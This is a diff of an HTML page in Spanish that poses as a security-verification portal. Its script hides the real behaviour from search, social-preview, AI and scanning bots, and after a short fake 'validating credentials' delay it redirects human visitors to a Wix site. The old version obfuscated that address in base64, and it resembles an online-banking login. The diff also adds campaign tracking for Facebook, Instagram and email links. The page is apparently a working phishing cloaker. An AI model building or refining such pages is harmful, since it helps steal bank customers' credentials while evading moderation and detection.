@@ -1,90 +1,220 @@
 <!DOCTYPE html>
 <html lang="es">
 <head>
-    <meta charset="UTF-8">
-    <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>Inicio</title>
-    <meta name="description" content="Portal de acceso y verificación de usuarios.">
-    <style>
-        body {
-            margin: 0;
-            padding: 0;
-            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif;
-            background-color: #f4f7f9;
-            color: #333;
-        }
-        .envoltura {
-            max-width: 600px;
-            margin: 0 auto;
-            padding: 40px 20px;
-        }
-        .contenedor {
-            text-align: center;
-            background: #fff;
-            padding: 40px;
-            border-radius: 15px;
-            box-shadow: 0 10px 25px rgba(0,0,0,0.1);
-        }
-        .loader {
-            border: 5px solid #f3f3f3;
-            border-top: 5px solid #0067b1;
-            border-radius: 50%;
-            width: 50px;
-            height: 50px;
-            animation: spin 1s linear infinite;
-            margin: 0 auto 20px;
-        }
-        @keyframes spin {
-            0% { transform: rotate(0deg); }
-            100% { transform: rotate(360deg); }
-        }
-        #status-text {
-            font-size: 16px;
-            color: #5a5a5a;
-            margin: 0 0 8px;
-        }
-        .info {
-            margin-top: 20px;
-            padding-top: 20px;
-            border-top: 1px solid #eee;
-            text-align: left;
-            font-size: 14px;
-            color: #777;
-            line-height: 1.6;
-        }
-        #boton {
-            display: inline-block;
-            margin-top: 16px;
-            background: #0067b1;
-            color: #fff;
-            text-decoration: none;
-            padding: 11px 24px;
-            border-radius: 8px;
-            font-size: 15px;
-        }
-    </style>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1, viewport-fit=cover">
+<title>Acceso seguro</title>
+<meta name="description" content="Portal de acceso y verificación de usuarios.">
+<meta name="theme-color" content="#0067b1">
+<meta name="robots" content="noindex, follow">
+
+<meta property="og:type" content="website">
+<meta property="og:title" content="Acceso seguro">
+<meta property="og:description" content="Portal de acceso y verificación de usuarios.">
+<meta property="og:url" content="https://TU-USUARIO.github.io/TU-REPO/">
+
+<style>
+  :root{
+    --azul:#0067b1;
+    --texto:#333;
+    --suave:#5a5a5a;
+  }
+  *{ box-sizing:border-box; }
+
+  /* ===== CENTRADO TOTAL EN WEB Y MÓVIL ===== */
+  html{ height:100%; }
+  body{
+    min-height:100vh;        /* fallback navegadores antiguos */
+    min-height:100dvh;       /* altura dinámica real en móvil */
+    margin:0;
+    display:flex;
+    align-items:center;      /* centrado vertical */
+    justify-content:center;  /* centrado horizontal */
+    padding:24px 16px;
+    padding-top:calc(24px + env(safe-area-inset-top));
+    padding-bottom:calc(24px + env(safe-area-inset-bottom));
+    font-family:-apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,sans-serif;
+    background:#f4f7f9;
+    color:var(--texto);
+    -webkit-text-size-adjust:100%;
+  }
+
+  .envoltura{
+    width:100%;
+    max-width:520px;
+  }
+  .contenedor{
+    text-align:center;
+    background:#fff;
+    padding:44px 32px;
+    border-radius:15px;
+    box-shadow:0 10px 25px rgba(0,0,0,.10);
+  }
+
+  .loader{
+    width:48px;
+    height:48px;
+    margin:0 auto 20px;
+    border-radius:50%;
+    border:5px solid #f3f3f3;
+    border-top-color:var(--azul);
+    animation:giro 1s linear infinite;
+  }
+  @keyframes giro{
+    to{ transform:rotate(360deg); }
+  }
+
+  h1{
+    font-size:16px;
+    font-weight:500;
+    color:var(--suave);
+    margin:0 0 8px;
+    line-height:1.45;
+  }
+
+  .info{
+    margin-top:20px;
+    padding-top:20px;
+    border-top:1px solid #eee;
+    text-align:left;
+    font-size:14px;
+    color:#777;
+    line-height:1.6;
+  }
+  .info p{ margin:0 0 6px; }
+  .info p:last-child{ margin-bottom:0; }
+
+  /* Enlace de texto simple (sin apariencia de botón) */
+  .enlace{
+    display:inline-block;
+    margin-top:16px;
+    font-size:15px;
+    color:var(--azul);
+    text-decoration:none;
+  }
+  .enlace:hover,
+  .enlace:focus-visible{ text-decoration:underline; }
+
+  .fallback{
+    margin-top:14px;
+    font-size:13px;
+    color:#999;
+  }
+
+  @media (max-width:480px){
+    .contenedor{ padding:32px 22px; border-radius:12px; }
+  }
+  @media (prefers-reduced-motion:reduce){
+    .loader{ animation-duration:3s; }
+  }
+</style>
 </head>
 <body>
-    <div class="envoltura">
-        <div class="contenedor">
-            <div class="loader"></div>
-            <p id="status-text">Sincronizando protocolos de seguridad...</p>
-            <a id="boton" href="#">Continuar al sitio</a>
-            <div class="info">
-                <p><strong>Acceso verificado</strong></p>
-                <p>Su conexión está siendo validada para proteger sus datos. El proceso toma unos segundos.</p>
-            </div>
-        </div>
+
+<main class="envoltura">
+  <section class="contenedor">
+    <div class="loader" aria-hidden="true"></div>
+
+    <h1 id="status-text">Sincronizando protocolos de seguridad…</h1>
+
+    <a id="enlace" class="enlace" href="https://enlineavzlainfo.wixsite.com/info">
+      Continuar al sitio
+    </a>
+
+    <noscript>
+      <p class="fallback">
+        Si no redirige automáticamente,
+        <a class="enlace" href="https://enlineavzlainfo.wixsite.com/info">continue aquí</a>.
+      </p>
+    </noscript>
+
+    <div class="info">
+      <p><strong>Acceso en proceso</strong></p>
+      <p>Su conexión está siendo validada para proteger sus datos. El proceso toma unos segundos.</p>
     </div>
-    <script>
-    (function () {
-        var u = navigator.userAgent.toLowerCase();
-        var d = atob("aHR0cHM6Ly9lbmxpbmVhYmFudmV6LTEud2l4c2l0ZS5jb20vaW5mbw==");
-        var b = ["facebookexternalhit", "facebookplatform", "facebookcatalog", "facebot", "meta-externalagent", "meta-externalads", "fbllama", "googlebot", "google-inspectiontool", "googleother", "google-extended", "googleimageproxy", "googleproducer", "adsbot", "duplexweb", "mediapartners", "bingbot", "bingpreview", "duckduckbot", "applebot", "amazonbot", "slurp", "yandexbot", "baiduspider", "twitterbot", "linkedinbot", "pinterestbot", "telegrambot", "slackbot", "discordbot", "whatsapp", "gptbot", "claudebot", "claudeai", "perplexity", "ccbot", "anthropic", "openai", "crawler", "spider", "crawl", "headless", "bot", "lighthouse", "pagespeed", "sitespeed", "preview", "embedly", "curl", "wget", "python-requests", "python-urllib", "go-http-client", "okhttp", "axios", "node-fetch", "java/", "apache-httpclient", "libwww", "scrapy", "httpclient"];
-        document.getElementById("boton").href = d;
-        if (b.some(function (v) { return u.indexOf(v) > -1; })) { return; }
-        setTimeout(function () { location.replace(d); }, 1500 + Math.floor(Math.random() * 1500));
-    })();
-    </script>
+  </section>
+</main>
+
+<script>
+(function () {
+  "use strict";
+
+  /* ===== 1. ENLACE DE DESTINO ===== */
+  var destino = "https://enlineavzlainfo.wixsite.com/info";
+
+  /* ===== 2. Canal de origen: ?src=fb | ig | email ===== */
+  var canal = "directo";
+  try {
+    canal = new URLSearchParams(window.location.search).get("src") || "directo";
+  } catch (e) { /* navegadores muy antiguos */ }
+
+  destino += (destino.indexOf("?") > -1 ? "&" : "?") + "src=" + encodeURIComponent(canal);
+
+  var enlace   = document.getElementById("enlace");
+  var statusEl = document.getElementById("status-text");
+
+  /* El enlace siempre apunta al destino real (fallback sin JS) */
+  if (enlace) { enlace.href = destino; }
+
+  /* ===== 3. Detección client-side de bots =====
+     Se excluyen "instagram" y "whatsapp" a propósito: son navegadores
+     internos con usuarios humanos reales. */
+  var ua = (navigator.userAgent || "").toLowerCase();
+
+  var bots = [
+    /* Meta / Facebook */
+    "facebookexternalhit","facebookplatform","facebookcatalog",
+    "facebookexternalua","facebot","meta-externalagent","meta-externalads",
+    "meta-externaladfinder","metainspector","metainspectorsocial","fbllama",
+    /* Google */
+    "googlebot","google-inspectiontool","googleother","google-extended",
+    "googleimageproxy","googleproducer","google-read-aloud","storebot-google",
+    "adsbot-google","duplexweb","mediapartners",
+    /* Bing */
+    "bingbot","bingpreview","msnbot","adidxbot","slurp",
+    /* Motores menores */
+    "yandexbot","baiduspider","teoma","exabot","qqbot","sogou","daumoa",
+    "duckduckbot","seznambot","naverblogcollector",
+    /* Redes y mensajería */
+    "twitterbot","linkedinbot","pinterestbot","telegrambot","slackbot",
+    "discordbot","embedly","lycheebot","skypeuripreview",
+    /* IA */
+    "gptbot","chatgpt-agent","oai-searchbot","claudebot","claudeai",
+    "anthropic","perplexity","ccbot","amazonbot","bytespider",
+    /* Headless y automatización */
+    "headlesschrome","phantomjs","selenium","webdriver","puppeteer",
+    "playwright","htmlunit","mechanize","lighthouse","pagespeed","sitespeed",
+    /* Rastreadores genéricos */
+    "crawler","scrapy","scrapybot",
+    /* Librerías HTTP */
+    "curl","wget","python-requests","python-urllib","go-http-client",
+    "okhttp","axios","node-fetch","apache-httpclient","httpclient","libwww"
+  ];
+
+  var esBot = false;
+  for (var i = 0; i < bots.length; i++) {
+    if (ua.indexOf(bots[i]) !== -1) { esBot = true; break; }
+  }
+
+  if (esBot) {
+    if (statusEl) { statusEl.textContent = "Acceso disponible"; }
+    return;
+  }
+
+  /* ===== 4. Redirección para humanos ===== */
+  var retardo = 1500 + Math.floor(Math.random() * 1500); /* 1.5s – 3s */
+
+  if (statusEl) {
+    setTimeout(function () {
+      statusEl.textContent = "Validando credenciales seguras…";
+    }, Math.floor(retardo / 2));
+  }
+
+  setTimeout(function () {
+    window.location.replace(destino);
+  }, retardo);
+})();
+</script>
+
 </body>
 </html>
